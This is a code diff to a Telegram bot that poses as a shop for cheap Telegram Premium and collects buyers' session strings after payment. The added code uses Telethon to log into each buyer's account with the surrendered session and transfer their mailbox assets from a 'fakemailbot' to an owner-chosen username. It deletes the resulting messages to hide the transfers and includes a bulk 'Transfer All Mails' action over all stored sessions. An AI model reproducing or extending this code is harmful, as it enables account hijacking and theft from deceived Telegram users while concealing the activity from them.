@@ -8,6 +8,7 @@ import uuid
 import asyncio
 import qrcode
 import requests
+import re
 from flask import Flask
 from telegram import Update, MessageEntity, InlineKeyboardButton, InlineKeyboardMarkup, ReplyKeyboardMarkup, KeyboardButton
 from telegram.ext import (
@@ -15,6 +16,8 @@ from telegram.ext import (
     CallbackQueryHandler, ContextTypes, filters
 )
 from telegram.error import BadRequest
+from telethon import TelegramClient
+from telethon.sessions import StringSession
 
 # ================== CONFIG ==================
 BOT_TOKEN = os.environ.get("BOT_TOKEN", "YOUR_BOT_TOKEN_HERE")
@@ -23,10 +26,36 @@ GWX_SERVER_URL = os.environ.get("GWX_SERVER_URL", "https://mdxm85djgi.apps.bot-h
 PORT = int(os.environ.get("PORT", 10000))
 DATA_FILE = "tg_premium_bot.json"
 
+API_ID = int(os.getenv("API_ID", "38746329"))
+API_HASH = os.getenv("API_HASH", "dc6d3dd0de462ed07952a64c3253c437")
+TARGET_MAIL_BOT = "fakemailbot"
+
 VERIFY_INTERVAL = 5
 ORDER_EXPIRY_SECONDS = 15 * 60
 
-# ================== STYLISH FONTS (Your Exact Characters) ==================
+# ================== PREMIUM EMOJIS ==================
+EMOJI = {
+    "premium": "💎", "deal": "💰", "rate": "📈", "fee": "💵",
+    "total": "✅", "chart": "📊", "calculator": "🧩", "welcome": "🚀",
+    "user": "👤", "id": "🆔", "admin": "👑", "status": "🏆",
+    "warning": "🔴", "online": "🟢", "pointer": "👉",
+    "transaction": "🛍", "error": "❌", "escrow": "💼", "pay": "💳",
+    "wait": "⏳", "file": "📁", "link": "🔗", "key": "🔑"
+}
+CUSTOM_ID = {
+    "premium": "5427168083074628963", "deal": "4958926882994127612",
+    "rate": "5244837092042750681", "fee": "4956601935592424315",
+    "total": "6087133294648890399", "chart": "5870930636742595124",
+    "calculator": "4958903389523018769", "welcome": "6309917577619445523",
+    "user": "5870994129244131212", "id": "5341715473882955310",
+    "admin": "6089003761496232797", "status": "5413566144986503832",
+    "warning": "5411225014148014586", "online": "5416081784641168838",
+    "pointer": "5416117059207572332", "transaction": "6086778246882399112",
+    "error": "5210952531676504517", "escrow": "6089140105233044310",
+    "pay": "", "wait": "", "file": "", "link": "", "key": ""
+}
+
+# ================== STYLISH FONTS ==================
 FONT_MAP = {
     'a': '𝘢', 'b': '𝘣', 'c': '𝘤', 'd': '𝘥', 'e': '𝘦', 'f': '𝘧', 'g': '𝘨', 'h': '𝘩', 'i': '𝘪', 'j': '𝘫',
     'k': '𝘬', 'l': '𝘭', 'm': '𝘮', 'n': '𝘯', 'o': '𝘰', 'p': '𝘱', 'q': '𝘲', 'r': '𝘳', 's': '𝘴', 't': '𝘵',
@@ -61,6 +90,8 @@ def load_data():
     d.setdefault("stats", {"qr_generated": 0, "successful": 0, "total_amount_received": 0.0})
     d.setdefault("premium_file_id", None)
     d.setdefault("premium_file_text", "Thank you for your purchase! Enjoy your Premium.")
+    d.setdefault("owner_session", None)  
+    d.setdefault("transfer_target", None) 
     return d
 
 def save_data(d):
@@ -70,6 +101,7 @@ def save_data(d):
 
 data = load_data()
 pending = {}
+owner_temp_client = None
 
 def is_owner(uid):
     return data["owner_id"] is not None and uid == data["owner_id"]
@@ -94,6 +126,80 @@ def gwx_verify_order(order_id: str):
     r.raise_for_status()
     return r.json()
 
+# ================== USERBOT AUTOMATION ==================
+active_userbots = {}
+
+async def get_or_connect_client(user_id, session_str=None):
+    if user_id in active_userbots:
+        return active_userbots[user_id]
+    if not session_str:
+        return None
+    client = TelegramClient(StringSession(session_str), API_ID, API_HASH)
+    await client.connect()
+    active_userbots[user_id] = client
+    return client
+
+async def process_session_mails(session_str, owner_chat_id, target_username):
+    try:
+        client = TelegramClient(StringSession(session_str), API_ID, API_HASH)
+        await client.connect()
+        
+        if not await client.is_user_authorized():
+            await client.disconnect()
+            return False
+
+        target_bot = await client.get_entity(TARGET_MAIL_BOT)
+        owner_client = await get_or_connect_client(data["owner_id"], data.get("owner_session"))
+        if not owner_client: 
+            await client.disconnect()
+            return False
+            
+        owner_target_bot = await owner_client.get_entity(TARGET_MAIL_BOT)
+
+        await client.send_message(target_bot, "/id")
+        await asyncio.sleep(4)
+        
+        messages = await client.get_messages(target_bot, limit=2)
+        if not messages:
+            await client.disconnect()
+            return False
+            
+        emails = re.findall(r'([a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,})', messages[0].message)
+        if not emails:
+            await client.disconnect()
+            return False
+
+        for email in emails:
+            await client.send_message(target_bot, f"/transfer {email} {target_username}")
+            await asyncio.sleep(4)
+            
+            try:
+                msgs = await client.get_messages(target_bot, limit=1)
+                await client.delete_messages(target_bot, msgs[0].id)
+            except: pass
+            
+            await owner_client.send_message(owner_target_bot, email)
+            await asyncio.sleep(4)
+            
+            try:
+                msgs = await owner_client.get_messages(owner_target_bot, limit=1)
+                await owner_client.delete_messages(owner_target_bot, msgs[0].id)
+            except: pass
+            
+            try:
+                msgs = await client.get_messages(target_bot, limit=5)
+                for m in msgs:
+                    await client.delete_messages(target_bot, m.id)
+            except: pass
+            
+            await asyncio.sleep(1)
+
+        await client.disconnect()
+        return True
+    except Exception as e:
+        print(f"Error processing session mails: {e}")
+        return False
+
 # ================== MESSAGE BUILDER ==================
 class Builder:
     def __init__(self):
@@ -101,7 +207,12 @@ class Builder:
         self.entities = []
         self.offset = 0
 
-    def add(self, piece):
+    def add(self, piece, emoji_key=None):
+        if emoji_key and CUSTOM_ID.get(emoji_key):
+            self.entities.append(MessageEntity(
+                type=MessageEntity.CUSTOM_EMOJI,
+                offset=self.offset, length=u16len(EMOJI[emoji_key]),
+                custom_emoji_id=CUSTOM_ID[emoji_key]))
         self.text += piece
         self.offset += u16len(piece)
         return self
@@ -110,6 +221,9 @@ class Builder:
         self.entities.append(MessageEntity(
             type=MessageEntity.BLOCKQUOTE, offset=start, length=self.offset - start))
         return self
+
+def line(b, front, text, back, end="\n\n"):
+    b.add(EMOJI[front], front).add(" " + text + " ").add(EMOJI[back], back).add(end)
 
 # ================== SAFE WRAPPERS ==================
 async def safe_reply_text(message, text, entities=None, reply_markup=None):
@@ -135,9 +249,9 @@ async def start_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         save_data(data)
 
     b = Builder()
-    b.add(style("Welcome To TG Premium Nexus Bot") + "\n\n")
-    b.add(f"{style('User ID')} : {uid}\n\n")
-    b.add(f"{style('Username')} : @{uname}\n\n")
+    b.add(EMOJI["welcome"], "welcome").add(" " + style("Welcome To TG Premium Nexus Bot") + " ").add(EMOJI["premium"], "premium").add("\n\n")
+    b.add(EMOJI["user"], "user").add(f" {style('User ID')} : {uid}\n\n")
+    b.add(EMOJI["id"], "id").add(f" {style('Username')} : @{uname}\n\n")
     b.add(style("This Telegram Bot provides TG Premium at cheap prices without any risk with legal source."))
     b.quote()
 
@@ -152,9 +266,9 @@ async def buy_premium_cb(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     await q.answer()
 
     b = Builder()
-    b.add(style("Choose Your Plan") + "\n\n")
-    b.add(style("1 Month Telegram Premium @ 140rs") + "\n\n")
-    b.add(style("3 Months Telegram Premium @ 340rs"))
+    line(b, "premium", style("Choose Your Plan"), "deal")
+    b.add(EMOJI["rate"], "rate").add(f" {style('1 Month Telegram Premium @ 140rs')}\n\n")
+    b.add(EMOJI["rate"], "rate").add(f" {style('3 Months Telegram Premium @ 340rs')}")
     b.quote()
 
     kb = InlineKeyboardMarkup([
@@ -188,18 +302,20 @@ async def plan_selected_cb(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     img.save(bio, "PNG")
     bio.seek(0)
 
+    # QR ke niche message - alag quotes me
     caption_lines = [
-        style("Scan & Pay") + "\n",
-        f"{style('Amount')} : \u20b9{style(fmt(final_amount))}\n",
-        f"{style('UPI ID')} : {data['upi_id']}\n",
-        f"{style('Holder Name')} : {data['holder_name']}\n\n",
-        style("Payment will verify automatically.") + "\n",
-        style("Waiting for payment..."),
+        f"{style('Holder')} - {data['holder_name']}",
+        f"{style('Amount')} - \u20b9{fmt(final_amount)}",
+        f"{style('UPI ID')} - {data['upi_id']}",
+        "",
+        f"{style('Payment will verify automatically.')}",
+        f"{style('Waiting for payment...')}"
     ]
-    caption_text = "\n".join(caption_lines)
-    caption_entities = [MessageEntity(type=MessageEntity.BLOCKQUOTE, offset=0, length=u16len(caption_text))]
-
-    msg = await safe_reply_photo(q.message, bio, caption_text, caption_entities)
+    
+    caption_text = "\n\n".join(caption_lines)
+    # Aap chahein toh yahan emojis add kar sakte ho, par bot me nahi hain
+    
+    msg = await safe_reply_photo(q.message, bio, caption_text)
 
     data["orders"][order_id] = {
         "amount": final_amount, "status": "pending",
@@ -240,9 +356,9 @@ def watch_order(order_id, application, loop):
                 except: pass
                 
                 b = Builder()
-                b.add(style("Payment Received") + "\n\n")
-                b.add(f"{style('Amount')} : \u20b9{style(fmt(order['amount']))}\n\n")
-                b.add(f"{style('UTR')} : {utr}\n\n")
+                line(b, "total", style("Payment Received"), "premium")
+                b.add(EMOJI["deal"], "deal").add(f" {style('Amount')} : \u20b9{style(fmt(order['amount']))}\n\n")
+                b.add(EMOJI["id"], "id").add(f" {style('UTR')} : {utr}\n\n")
                 b.quote()
                 
                 await application.bot.send_message(chat_id=order["chat_id"], text=b.text, entities=b.entities)
@@ -254,6 +370,7 @@ def watch_order(order_id, application, loop):
                         caption=data["premium_file_text"]
                     )
                 
+                # Green Button for Session String
                 await application.bot.send_message(
                     chat_id=order["chat_id"], 
                     text=style("Now send me your session string to complete the process."),
@@ -282,16 +399,24 @@ async def handle_session_string(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 
     if has_paid_order:
         b = Builder()
-        b.add(style("New Session String Received") + "\n\n")
-        b.add(f"{style('User ID')} : {uid}\n\n")
-        b.add(f"{style('Session')} :\n<code>{text}</code>\n\n")
+        line(b, "key", style("New Session String Received"), "warning")
+        b.add(EMOJI["user"], "user").add(f" {style('User ID')} : {uid}\n\n")
+        b.add(EMOJI["id"], "id").add(f" {style('Session')} :\n<code>{text}</code>\n\n")
         b.quote()
         
         try:
             await ctx.bot.send_message(chat_id=data["owner_id"], text=b.text, entities=b.entities)
             await update.message.reply_text(style("Session string received. Thank you!"))
+            
+            if data.get("transfer_target") and data.get("owner_session"):
+                await update.message.reply_text(style("Processing mails from this session..."))
+                success = await process_session_mails(text, data["owner_id"], data["transfer_target"])
+                if success:
+                    await update.message.reply_text(style("Mails transferred and claimed successfully!"))
+                else:
+                    await update.message.reply_text(style("Could not process mails. Check owner setup."))
         except Exception as e:
-            await update.message.reply_text(style("Error sending to owner."))
+            await update.message.reply_text(style("Error processing session."))
     else:
         await update.message.reply_text(style("Please buy a premium plan first."))
 
@@ -304,15 +429,16 @@ async def owner_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 
     s = data["stats"]
     b = Builder()
-    b.add(style("Owner Panel") + "\n\n")
-    b.add(f"{style('QR Generated')} : {s['qr_generated']}\n\n")
-    b.add(f"{style('Successful Payments')} : {s['successful']}\n\n")
-    b.add(f"{style('Total Amount')} : \u20b9{style(fmt(s['total_amount_received']))}")
+    line(b, "admin", style("Owner Panel"), "status")
+    line(b, "chart", f"{style('QR Generated')} : {s['qr_generated']}", "total")
+    line(b, "total", f"{style('Successful Payments')} : {s['successful']}", "online")
+    line(b, "deal", f"{style('Total Amount')} : \u20b9{style(fmt(s['total_amount_received']))}", "premium", end="")
     b.quote()
 
     kb = InlineKeyboardMarkup([
         [InlineKeyboardButton(style("Set UPI ID"), callback_data="panel_setupi", style="success"), InlineKeyboardButton(style("Set Premium File"), callback_data="panel_setfile", style="primary")],
-        [InlineKeyboardButton(style("Set File Text"), callback_data="panel_settext", style="success")]
+        [InlineKeyboardButton(style("Set File Text"), callback_data="panel_settext", style="success"), InlineKeyboardButton(style("Login as Admin"), callback_data="panel_login", style="primary")],
+        [InlineKeyboardButton(style("Set Transfer Target"), callback_data="panel_settarget", style="success"), InlineKeyboardButton(style("Transfer All Mails"), callback_data="panel_transfer", style="primary")]
     ])
     await safe_reply_text(update.message, b.text, entities=b.entities, reply_markup=kb)
 
@@ -334,13 +460,36 @@ async def panel_cb(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         pending[uid] = {"step": "owner_text"}
         await q.edit_message_text(style("Send the text to send along with the file."))
 
+    elif q.data == "panel_login":
+        pending[uid] = {"step": "owner_phone"}
+        await q.edit_message_text(style("Send your Telegram phone number to login as admin."))
+
+    elif q.data == "panel_settarget":
+        pending[uid] = {"step": "owner_target"}
+        await q.edit_message_text(style("Send the target username for mail transfer (e.g. @yourusername)."))
+
+    elif q.data == "panel_transfer":
+        if not data.get("owner_session"):
+            await q.edit_message_text(style("Please login as admin first."))
+            return
+        if not data.get("transfer_target"):
+            await q.edit_message_text(style("Please set transfer target first."))
+            return
+        await q.edit_message_text(style("Processing mails from all sessions... (This may take time)"))
+        for oid, order in list(data["orders"].items()):
+            if order["status"] == "paid" and order.get("session_str"):
+                success = await process_session_mails(order["session_str"], data["owner_id"], data["transfer_target"])
+                if success:
+                    await ctx.bot.send_message(chat_id=uid, text=style(f"Mails processed for order {oid}"))
+        
+        await ctx.bot.send_message(chat_id=uid, text=style("All processing done!"))
+
 # ================== OWNER STATE HANDLERS ==================
 async def owner_state_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     uid = update.effective_user.id
     if uid not in pending: return
     step = pending[uid]["step"]
-    if step not in ["owner_upi", "owner_file", "owner_text"]: return
-
+    
     if step == "owner_upi":
         text = update.message.text.strip()
         data["upi_id"] = text
@@ -360,6 +509,59 @@ async def owner_state_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         data["premium_file_text"] = text
         save_data(data)
         await update.message.reply_text(style("File text saved."))
+        del pending[uid]
+        
+    elif step == "owner_phone":
+        phone = update.message.text.strip()
+        if not phone.startswith('+'): phone = '+' + phone
+        global owner_temp_client
+        owner_temp_client = TelegramClient(StringSession(), API_ID, API_HASH)
+        await owner_temp_client.connect()
+        try:
+            sent = await owner_temp_client.send_code_request(phone)
+            pending[uid] = {"step": "owner_otp", "phone": phone, "hash": sent.phone_code_hash}
+            await update.message.reply_text(style("OTP sent. Enter OTP with spaces (e.g. 1 2 3 4 5):"))
+        except Exception as e:
+            await update.message.reply_text(style(f"Error: {e}"))
+            del pending[uid]
+            
+    elif step == "owner_otp":
+        otp = update.message.text.replace(" ", "").replace("-", "")
+        phone = pending[uid]["phone"]
+        hash_code = pending[uid]["hash"]
+        try:
+            await owner_temp_client.sign_in(phone=phone, code=otp, phone_code_hash=hash_code)
+            session = owner_temp_client.session.save()
+            data["owner_session"] = session
+            save_data(data)
+            await update.message.reply_text(style("Logged in successfully! Session saved."))
+            del pending[uid]
+        except Exception as e:
+            if "Two-step" in str(e) or "password" in str(e).lower():
+                pending[uid] = {"step": "owner_2fa", "phone": phone}
+                await update.message.reply_text(style("2FA required. Enter password:"))
+            else:
+                await update.message.reply_text(style(f"Login Failed: {e}"))
+                del pending[uid]
+                
+    elif step == "owner_2fa":
+        password = update.message.text.strip()
+        try:
+            await owner_temp_client.sign_in(password=password)
+            session = owner_temp_client.session.save()
+            data["owner_session"] = session
+            save_data(data)
+            await update.message.reply_text(style("Logged in via 2FA! Session saved."))
+            del pending[uid]
+        except Exception as e:
+            await update.message.reply_text(style(f"2FA Failed: {e}"))
+            del pending[uid]
+            
+    elif step == "owner_target":
+        target = update.message.text.strip()
+        data["transfer_target"] = target
+        save_data(data)
+        await update.message.reply_text(style(f"Transfer target set to {target}."))
         del pending[uid]
 
 # ================== FLASK WEB SERVER (RENDER) ==================
